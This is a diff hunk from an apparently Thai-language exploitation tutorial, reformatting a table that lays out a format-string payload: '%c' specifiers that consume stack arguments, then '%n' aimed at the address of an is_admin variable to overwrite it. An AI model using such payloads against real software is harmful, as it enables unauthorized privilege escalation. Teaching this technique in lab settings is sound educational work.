@@ -177,11 +177,11 @@ C:\pwn>echo %errorlevel%
 
 เพราะฉะนั้นแล้วเราต้องใช้วิธีบ้าน ๆ คือใส่ `%c` ไป **กิน** argument ทิ้งทีละตัว จนกว่าจะถึงตัวที่เราต้องการ
 
-```stack title="Payload ใน buf (24 bytes + address)"
-argument ตัวที่ 6 | %c%c%c%c | กิน argument ตัวที่ 1 - 4
-argument ตัวที่ 7 | %c%c%c%c | กิน argument ตัวที่ 5 - 8
-argument ตัวที่ 8 | %nAAAAAA | `%n` ใช้ argument ตัวที่ 9 ส่วน `A` ใส่ให้ครบ 8 bytes
-! argument ตัวที่ 9 | address ของ is_admin | `%n` เขียนลงที่นี่
+```payload title="Payload ใน buf (เริ่มที่ argument ตัวที่ 6 ช่องละ 8 bytes)"
+"%c%c%c%c" | arg 6: กิน argument ตัวที่ 1 - 4 #dim
+"%c%c%c%c" | arg 7: กิน argument ตัวที่ 5 - 8 #dim
+"%nAAAAAA" | arg 8: `%n` ใช้ argument ตัวที่ 9 #gold
+is_admin_addr[6] | arg 9: address ของ `is_admin` ที่ `%n` เขียนลงไป #red
 ```
 
 - `buf` เริ่มที่ argument ตัวที่ 6 และ แต่ละตัวกินที่ 8 bytes
